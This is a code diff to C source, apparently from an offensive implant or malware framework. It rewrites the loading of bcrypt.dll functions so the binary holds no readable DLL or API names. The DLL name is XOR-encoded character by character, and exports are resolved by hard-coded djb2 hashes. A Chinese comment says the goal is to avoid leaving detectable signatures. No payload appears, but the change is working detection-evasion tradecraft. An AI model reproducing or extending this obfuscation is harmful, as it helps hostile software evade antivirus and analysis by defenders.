@@ -9,6 +9,7 @@
 #include "Crypt.h"
 #include "utils.h"
 #include "ApiLoader.h"
+#include "ProcLoader.h"
 
 #include <bcrypt.h>
 
@@ -84,22 +85,33 @@ static int CngInitOnce(void)
 {
 	HMODULE hBcrypt;
 	BCRYPT_ALG_HANDLE alg = NULL;
+	char  dllName[12];
 
 	if (!ApiWin || !ApiWin->LoadLibraryA || !ApiWin->GetProcAddress)
 		return 0;
 
-	hBcrypt = ApiWin->LoadLibraryA("bcrypt.dll");
+	/* 特征：不在二进制里留下 "bcrypt.dll" 与任何 BCrypt* 明文函数名。
+	   DLL 名按 ApiLoader 的 HdChrA 逐字符编码（编译期折成异或后的常量），
+	   函数名改成按 djb2 哈希从导出表里找（GetSymbolAddress，与 ApiLoader 同一套种子）。 */
+	dllName[0]  = HdChrA('b'); dllName[1]  = HdChrA('c'); dllName[2]  = HdChrA('r');
+	dllName[3]  = HdChrA('y'); dllName[4]  = HdChrA('p'); dllName[5]  = HdChrA('t');
+	dllName[6]  = HdChrA('.'); dllName[7]  = HdChrA('d'); dllName[8]  = HdChrA('l');
+	dllName[9]  = HdChrA('l'); dllName[10] = 0;
+	for (int i = 0; i < 10; i++)   /* 只解 10 个有效字符，别把结尾的 0 也异或掉 */
+		dllName[i] = HdChrA(dllName[i]);
+
+	hBcrypt = ApiWin->LoadLibraryA(dllName);
 	if (!hBcrypt)
 		return 0;
 
-	fnOpen        = (pfnBCryptOpenAlgorithmProvider)  ApiWin->GetProcAddress(hBcrypt, "BCryptOpenAlgorithmProvider");
-	fnClose       = (pfnBCryptCloseAlgorithmProvider) ApiWin->GetProcAddress(hBcrypt, "BCryptCloseAlgorithmProvider");
-	fnSetProperty = (pfnBCryptSetProperty)            ApiWin->GetProcAddress(hBcrypt, "BCryptSetProperty");
-	fnGenKey      = (pfnBCryptGenerateSymmetricKey)   ApiWin->GetProcAddress(hBcrypt, "BCryptGenerateSymmetricKey");
-	fnDestroyKey  = (pfnBCryptDestroyKey)             ApiWin->GetProcAddress(hBcrypt, "BCryptDestroyKey");
-	fnEncrypt     = (pfnBCryptEncrypt)                ApiWin->GetProcAddress(hBcrypt, "BCryptEncrypt");
-	fnDecrypt     = (pfnBCryptDecrypt)                ApiWin->GetProcAddress(hBcrypt, "BCryptDecrypt");
-	fnGenRandom   = (pfnBCryptGenRandom)              ApiWin->GetProcAddress(hBcrypt, "BCryptGenRandom");
+	fnOpen        = (pfnBCryptOpenAlgorithmProvider)  GetSymbolAddress(hBcrypt, 0x2F92963Cu);
+	fnClose       = (pfnBCryptCloseAlgorithmProvider) GetSymbolAddress(hBcrypt, 0x4308C800u);
+	fnSetProperty = (pfnBCryptSetProperty)            GetSymbolAddress(hBcrypt, 0x87651269u);
+	fnGenKey      = (pfnBCryptGenerateSymmetricKey)   GetSymbolAddress(hBcrypt, 0xF61D0DA9u);
+	fnDestroyKey  = (pfnBCryptDestroyKey)             GetSymbolAddress(hBcrypt, 0xF020386Bu);
+	fnEncrypt     = (pfnBCryptEncrypt)                GetSymbolAddress(hBcrypt, 0xDDFF527Du);
+	fnDecrypt     = (pfnBCryptDecrypt)                GetSymbolAddress(hBcrypt, 0x7C06A813u);
+	fnGenRandom   = (pfnBCryptGenRandom)              GetSymbolAddress(hBcrypt, 0x42D34DF3u);
 
 	if (!fnOpen || !fnSetProperty || !fnGenKey || !fnDestroyKey || !fnEncrypt || !fnDecrypt)
 		return 0;
